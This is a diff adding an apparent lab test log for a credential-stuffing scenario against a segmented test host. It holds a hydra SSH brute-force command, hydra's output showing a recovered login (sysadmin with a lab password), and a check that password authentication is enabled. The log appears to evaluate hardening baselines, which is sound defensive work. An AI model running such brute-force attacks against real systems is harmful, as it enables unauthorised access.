@@ -1,0 +1,16 @@
+VPN-position credential-stuffing scenario against T=t2 (segmented) — 2026-08-20T14:37:24Z
+fail2ban sshd jail: not active on this host (expected on T1/T2 baseline — only T3's Ansible run starts+tunes it)
+
+$ hydra -L admin_users.txt -P admin_passwords.txt -t 1 ssh://172.20.3.10 (from vpn-client-sim, -t 1 = sequential, so fail2ban's findtime window has a fair chance to matter; 90s bound)
+Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-08-20 14:37:24
+[DATA] max 1 task per 1 server, overall 1 task, 6 login tries (l:1/p:6), ~6 tries per task
+[DATA] attacking ssh://172.20.3.10:22/
+[22][ssh] host: 172.20.3.10   login: sysadmin   password: LabAdmin_2026!
+[STATUS] attack finished for 172.20.3.10 (valid pair found)
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-08-20 14:37:34
+
+$ effective PasswordAuthentication setting on admin-bastion (0=inherits/absent means default 'yes' — see docker/admin-bastion/sshd_config.baseline):
+passwordauthentication yes
